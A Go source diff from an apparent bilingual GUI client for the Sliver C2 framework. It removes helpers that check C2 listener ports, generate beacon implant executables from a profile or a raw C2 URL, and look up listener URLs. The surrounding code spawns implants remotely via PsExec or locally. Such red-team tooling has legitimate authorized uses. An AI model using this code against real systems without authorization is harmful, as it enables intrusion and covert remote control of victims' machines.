@@ -2,12 +2,9 @@ package app
 
 import (
 	"fmt"
-	"net/url"
-	"strconv"
 	"strings"
 	"time"
 
-	"github.com/bishopfox/sliver/protobuf/clientpb"
 	"github.com/bishopfox/sliver/protobuf/commonpb"
 	"github.com/bishopfox/sliver/protobuf/sliverpb"
 )
@@ -127,133 +124,6 @@ func (a *App) ScriptSpawnWindows(sessionID, targetHost string, targetPort int, u
 	}
 
 	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("[+] Spawned on %s via PsExec\n[+] Service: %s\n[+] C2: %s\n[+] New beacon incoming...\n%s", "[+] 已通过 PsExec 在 %s 上生成\n[+] 服务：%s\n[+] C2：%s\n[+] 新信标即将回连…\n%s"), targetHost, svcName, listenerURL, output)}
-}
-
-// checkListenerPorts returns a human-readable warning if none of the given C2
-// URLs have a matching running listener port on the teamserver. Empty string
-// means a viable listener is up (or we couldn't resolve any port, in which case
-// we do not block). This is what turns a silent no-show spawn into an actionable
-// error instead of "will appear shortly" for an implant that can never check in.
-func (a *App) checkListenerPorts(c2URLs []string) string {
-	lang := a.currentLanguage()
-	client, err := a.requireClient()
-	if err != nil {
-		return err.Error()
-	}
-	jobs, err := client.RPC.GetJobs(a.ctx, &commonpb.Empty{})
-	if err != nil {
-		return "" // can't list jobs — don't block the spawn on our own check
-	}
-
-	livePorts := map[uint32]bool{}
-	var have []string
-	for _, j := range jobs.Active {
-		if j.Port != 0 {
-			livePorts[j.Port] = true
-		}
-		have = append(have, fmt.Sprintf("%s:%d", strings.ToLower(j.Name), j.Port))
-	}
-
-	// Match by port (the strongest signal — e.g. a C2 on :31337 with no listener
-	// there). Only warn when we positively know no port matches.
-	var wanted []string
-	sawPort := false
-	for _, cu := range c2URLs {
-		u, perr := url.Parse(cu)
-		if perr != nil || u.Port() == "" {
-			continue
-		}
-		p64, cerr := strconv.ParseUint(u.Port(), 10, 32)
-		if cerr != nil {
-			continue
-		}
-		sawPort = true
-		wanted = append(wanted, cu)
-		if livePorts[uint32(p64)] {
-			return "" // a listener is bound on this C2 port
-		}
-	}
-	if !sawPort {
-		return "" // couldn't resolve any port — don't block
-	}
-	return fmt.Sprintf(localizedText(lang,
-		"target C2 %s but no listener is running on that port.\nActive listeners: %s.\nStart a matching listener (Listeners panel, or e.g. `mtls <port>` in the server console) or use a C2 that matches a live listener.",
-		"目标 C2 为 %s，但对应端口上没有正在运行的监听器。\n活动监听器：%s。\n请启动匹配的监听器（“监听器”面板，或在服务器控制台中使用 `mtls <port>`），或改用与活动监听器匹配的 C2。"),
-		strings.Join(wanted, ", "), strings.Join(have, ", "))
-}
-
-// checkProfileListener is the profile-name form of checkListenerPorts: it loads
-// the profile and checks all of its C2 endpoints.
-func (a *App) checkProfileListener(profileName string) string {
-	config, err := a.profileConfig(profileName)
-	if err != nil {
-		return fmt.Sprintf(a.uiText("failed to load profile '%s': %v", "加载配置 '%s' 失败：%v"), profileName, err)
-	}
-	var urls []string
-	for _, c2 := range config.C2 {
-		urls = append(urls, c2.URL)
-	}
-	return a.checkListenerPorts(urls)
-}
-
-// autoGenerate builds a fresh implant. profileOrURL may be EITHER a saved
-// profile name (resolved via profileConfig) OR a raw C2 URL like
-// "mtls://10.10.10.1:8443" (built directly). The URL form is what the remote
-// spawn recipes (ScriptSpawnLinux/Windows) pass; the profile form is what the
-// local spawn passes.
-func (a *App) autoGenerate(osTarget, arch, profileOrURL string, isBeacon bool) ([]byte, string, error) {
-	client, err := a.requireClient()
-	if err != nil {
-		return nil, "", err
-	}
-
-	if profileOrURL == "" {
-		return nil, "", fmt.Errorf("%s", a.uiText("a profile name or C2 URL is required", "配置名称或 C2 URL 不能为空"))
-	}
-
-	var config *clientpb.ImplantConfig
-	if strings.Contains(profileOrURL, "://") {
-		// Raw C2 URL — build a config directly (no saved profile needed).
-		config = a.buildImplantConfig(GenerateRequest{
-			GOOS:   osTarget,
-			GOARCH: arch,
-			Format: "exe",
-			C2URL:  profileOrURL,
-			Beacon: isBeacon,
-		})
-	} else {
-		config, err = a.profileConfig(profileOrURL)
-		if err != nil {
-			return nil, "", fmt.Errorf(a.uiText("failed to load profile '%s': %v", "加载配置 '%s' 失败：%v"), profileOrURL, err)
-		}
-	}
-
-	// Override the OS/Arch based on what the user requested via spawn
-	if osTarget != "" {
-		config.GOOS = osTarget
-	}
-	if arch != "" {
-		config.GOARCH = arch
-	}
-	config.IsBeacon = isBeacon
-	if isBeacon && config.BeaconInterval <= 0 {
-		// A profile built for session mode has no interval; forcing beacon mode
-		// without one yields a 0s-interval beacon that never schedules a check-in
-		// (queued commands like `interactive`/`pwd` never run). Default to 60s.
-		config.BeaconInterval = 60 * int64(time.Second)
-	}
-	config.Format = clientpb.OutputFormat_EXECUTABLE
-
-	generated, err := client.RPC.Generate(a.ctx, &clientpb.GenerateReq{Config: config})
-	if err != nil {
-		return nil, "", fmt.Errorf(a.uiText("generate from '%s' failed: %v", "从 '%s' 生成失败：%v"), profileOrURL, err)
-	}
-	if generated.File == nil || len(generated.File.Data) == 0 {
-		return nil, "", fmt.Errorf(a.uiText("generate returned empty implant (source: %s)", "生成结果为空植入体（来源：%s）"), profileOrURL)
-	}
-
-	implantName := fmt.Sprintf("spawn_%d", time.Now().UnixNano()%1000000)
-	return generated.File.Data, implantName, nil
 }
 
 // ─── Spawn (local — like CS "spawn x64 http") ────────────────────────────────
@@ -378,55 +248,4 @@ func (a *App) ScriptSpawnLocal(sessionID, targetOS, arch, profileName string) Sc
 		Output: fmt.Sprintf(a.uiText("[+] Spawned %s/%s from profile '%s'\n[+] Path: %s\n[!] No check-in within 12s. If this profile is a beacon, wait for its check-in interval. Otherwise verify the listener is up and matches the profile's C2, and that AV isn't blocking the implant.", "[+] 已生成 %s/%s（配置 '%s'）\n[+] 路径：%s\n[!] 12 秒内未回连。如果该配置是信标，请等待其回连间隔；否则请确认监听器正在运行且与配置的 C2 匹配，并检查 AV 是否阻止了植入体。"),
 			targetOS, arch, profileName, remotePath),
 	}
-}
-
-// findListenerURL finds a running listener of the given type and returns its C2 URL.
-//
-//nolint:unused // helper for upcoming spawn/jump flows that build against a live listener
-func (a *App) findListenerURL(listenerType string) (string, error) {
-	client, err := a.requireClient()
-	if err != nil {
-		return "", err
-	}
-
-	jobs, err := client.RPC.GetJobs(a.ctx, &commonpb.Empty{})
-	if err != nil {
-		return "", fmt.Errorf(a.uiText("cannot list jobs: %v", "无法列出作业：%v"), err)
-	}
-
-	listenerType = strings.ToLower(listenerType)
-
-	for _, job := range jobs.Active {
-		jobName := strings.ToLower(job.Name)
-		// Match listener type
-		matched := false
-		switch listenerType {
-		case "mtls", "tls":
-			matched = strings.Contains(jobName, "mtls") || strings.Contains(jobName, "mutual")
-		case "http":
-			matched = strings.Contains(jobName, "http") && !strings.Contains(jobName, "https")
-		case "https":
-			matched = strings.Contains(jobName, "https")
-		case "dns":
-			matched = strings.Contains(jobName, "dns")
-		case "wg", "wireguard":
-			matched = strings.Contains(jobName, "wg") || strings.Contains(jobName, "wireguard")
-		default:
-			// Try exact match
-			matched = strings.Contains(jobName, listenerType)
-		}
-
-		if matched {
-			host := "0.0.0.0"
-			port := job.Port
-			// Build URL
-			proto := listenerType
-			if proto == "tls" {
-				proto = "mtls"
-			}
-			return fmt.Sprintf("%s://%s:%d", proto, host, port), nil
-		}
-	}
-
-	return "", fmt.Errorf(a.uiText("no active '%s' listener found. Start one first (Listeners panel or: mtls/http/https/dns in Server console)", "未找到活动的 '%s' 监听器。请先启动监听器（“监听器”面板，或在服务器控制台中使用 mtls/http/https/dns）"), listenerType)
 }
